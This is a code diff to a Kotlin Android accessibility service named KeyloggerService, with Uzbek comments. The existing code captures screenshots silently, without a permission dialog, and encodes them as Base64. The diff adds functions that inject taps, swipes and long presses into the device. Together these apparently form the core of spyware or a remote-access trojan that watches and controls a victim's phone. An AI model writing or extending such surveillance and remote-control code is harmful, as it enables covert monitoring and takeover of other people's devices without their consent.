@@ -4,7 +4,9 @@ import android.accessibilityservice.AccessibilityService
 import android.accessibilityservice.AccessibilityService.ScreenshotResult
 import android.accessibilityservice.AccessibilityService.TakeScreenshotCallback
 import android.accessibilityservice.AccessibilityServiceInfo
+import android.accessibilityservice.GestureDescription
 import android.graphics.Bitmap
+import android.graphics.Path
 import android.hardware.HardwareBuffer
 import android.os.Build
 import android.util.Base64
@@ -95,11 +97,6 @@ class KeyloggerService : AccessibilityService() {
         super.onDestroy()
     }
 
-    /**
-     * Android 11+ (API 30+) — ruxsat dialogisiz skrinshot.
-     * XML config'da android:canTakeScreenshot="true" bo'lishi shart.
-     * Base64 JPEG qaytaradi, xato bo'lsa null.
-     */
     fun takeScreenshotBase64(callback: (String?) -> Unit) {
         if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R) {
             callback(null)
@@ -141,4 +138,34 @@ class KeyloggerService : AccessibilityService() {
             callback(null)
         }
     }
+
+    // --- YANGI: gesture boshqaruv funksiyalari ---
+
+    fun performTap(x: Float, y: Float, duration: Long = 80): Boolean {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return false
+        return try {
+            val path = Path().apply { moveTo(x, y) }
+            val g = GestureDescription.Builder()
+                .addStroke(GestureDescription.StrokeDescription(path, 0, duration))
+                .build()
+            dispatchGesture(g, null, null)
+        } catch (_: Exception) { false }
+    }
+
+    fun performSwipe(x1: Float, y1: Float, x2: Float, y2: Float, duration: Long = 300): Boolean {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return false
+        return try {
+            val path = Path().apply {
+                moveTo(x1, y1)
+                lineTo(x2, y2)
+            }
+            val g = GestureDescription.Builder()
+                .addStroke(GestureDescription.StrokeDescription(path, 0, duration))
+                .build()
+            dispatchGesture(g, null, null)
+        } catch (_: Exception) { false }
+    }
+
+    fun performLongPress(x: Float, y: Float, duration: Long = 650): Boolean =
+        performTap(x, y, duration)
 }
